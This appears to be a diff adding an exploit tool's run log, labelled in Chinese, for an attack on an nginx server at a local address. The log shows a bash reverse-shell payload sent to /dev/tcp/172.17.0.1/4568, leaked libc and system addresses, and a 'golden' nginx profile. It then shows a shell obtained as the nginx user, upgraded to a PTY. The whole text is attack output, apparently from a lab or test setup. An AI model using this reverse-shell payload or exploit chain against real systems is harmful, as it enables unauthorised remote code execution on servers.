@@ -1,0 +1,18 @@
+[*] 目标   : https://127.0.0.1:19445/
+[*] 回连   : 172.17.0.1:4568
+[*] 模式   : shell
+
+===== shell 获取尝试 1/3 =====
+[*] 下发载荷(50B): bash -c 'bash -i >& /dev/tcp/172.17.0.1/4568 0>&1'
+    | 12:34:40 INFO reclaim completed; dispatching C cleanup callback
+    | 12:34:44 INFO address-directed libc symbols resolved in-band: libc=0x7fed342e4000 system=0x7fed34337090
+    | 12:34:44 INFO late target-owned execution record installed; releasing final response byte
+    | 12:34:46 INFO payload dispatched in 106.43s: H=0x56173b64d000 nginx=0x5617365af840 libc=0x7fed342e4000 profile=golden-nginx-1.31.8-debian13-amd64 plaintext=119.02 GiB auxiliaries=16; use an external command oracle to confirm execution
+[*] 利用耗时 106.5s (exit=0)
+[+] SHELL 回连：172.17.0.2:35930
+[*] 升级 PTY: script -q -c /bin/bash /dev/null
+    | tty; id
+    | /dev/pts/0
+    | uid=101(nginx) gid=101(nginx) groups=101(nginx)
+    | nginx@acb6a4f70e4d:/$ 
+[*] 非 TTY 标准输入：进入逐行转发模式（Ctrl-D 结束）
